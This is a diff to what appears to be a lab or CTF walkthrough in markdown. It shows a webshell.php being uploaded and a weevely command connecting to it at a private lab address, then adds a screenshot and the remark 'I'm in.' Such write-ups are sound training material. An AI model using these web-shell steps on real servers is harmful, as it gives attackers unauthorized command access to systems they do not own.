@@ -13,7 +13,10 @@ put webshell.php # your name of webshell you created
 <img width="405" height="210" alt="image" src="https://github.com/user-attachments/assets/fb41ae1d-ad9e-4f82-902e-8468828f62c9" />
 <img width="901" height="170" alt="image" src="https://github.com/user-attachments/assets/1a85b46b-4e1f-4c02-a425-2a82e6bf7b7f" />
 
-
 Afterwards:
 
 `weevely http://10.0.5.25/upload/webshell.php (password)`
+
+<img width="698" height="313" alt="image" src="https://github.com/user-attachments/assets/17735ea5-9d73-4284-8f9e-431c4092e1e3" />
+
+I'm in.
